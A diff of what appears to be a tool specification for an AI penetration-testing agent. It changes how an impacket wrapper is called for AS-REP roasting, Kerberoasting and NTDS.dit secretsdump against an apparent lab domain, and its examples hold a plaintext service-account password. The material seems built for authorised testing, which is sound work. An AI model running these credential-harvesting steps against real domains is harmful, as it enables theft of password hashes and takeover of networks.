@@ -446,20 +446,20 @@ netexec: params = {"protocol":"smb|ldap|winrm","action":"auth-check|shares|users
             "rationale":"verify svc_sql:Summer2025! credential",
             "params":{"protocol":"smb","action":"auth-check","targets":["10.20.0.10"],"username":"svc_sql","password":"Summer2025!"}}
 
-impacket: params = {"action":"kerberoast|asreproast|secretsdump-ntds","domain":"example.local","username":"...","password":"...","target_user":"..."}
-  - REQUIRED: params.action. Choosing the wrong action wastes a call.
-  - action=asreproast: bob is the canonical asreproast target (DoesNotRequirePreAuth flag);
-    params.username + params.password OPTIONAL (you can roast WITHOUT creds when the
-    target user has no-preauth). Provide params.target_user when probing one specific account.
-  - action=kerberoast: requires a valid domain user cred (params.username + params.password).
-    The wrapper enumerates SPN-enabled accounts and requests TGS hashes for each.
-  - action=secretsdump-ntds: requires DA-level cred + extracts the NTDS.dit hashes via DRSUAPI.
-  - target is the DC IPv4. Common IPs: 10.20.0.10 (the DC). NEVER a username as target.
+impacket: params = {"action":"kerberoast|asreproast|secretsdump-ntds","domain":"example.local","username":"...","password":"...","no_pass":true/false,"target_user":"..."}
+  - REQUIRED: params.action, params.domain, params.username (ALWAYS, no matter the action).
+  - action=asreproast: username = the no-preauth target user (e.g. "bob"), no_pass=true,
+    NO password. Without no_pass, the wrapper expects a valid cred for LDAP-side enum.
+  - action=kerberoast: username + password = a valid domain user. Wrapper enumerates
+    SPN-enabled accounts (svc_sql, svc_web) and requests TGS hashes.
+  - action=secretsdump-ntds: DA-level cred required; extracts NTDS.dit hashes via DRSUAPI.
+  - target is the DC IPv4 (10.20.0.10). NEVER a username as target.
+  - target_user (optional) narrows asreproast or kerberoast to one principal.
   Example: {"tool":"impacket","target":"10.20.0.10","action":"discovery",
-            "rationale":"AS-REP roast bob (no preauth required)",
-            "params":{"action":"asreproast","domain":"example.local","target_user":"bob"}}
+            "rationale":"AS-REP roast bob (DoesNotRequirePreAuth)",
+            "params":{"action":"asreproast","domain":"example.local","username":"bob","no_pass":true}}
   Example: {"tool":"impacket","target":"10.20.0.10","action":"discovery",
-            "rationale":"Kerberoast SPN-enabled accounts with svc_sql cred",
+            "rationale":"Kerberoast SPN accounts with svc_sql cred",
             "params":{"action":"kerberoast","domain":"example.local","username":"svc_sql","password":"Summer2025!"}}
 
 === ACTIONS PER CATEGORY ===
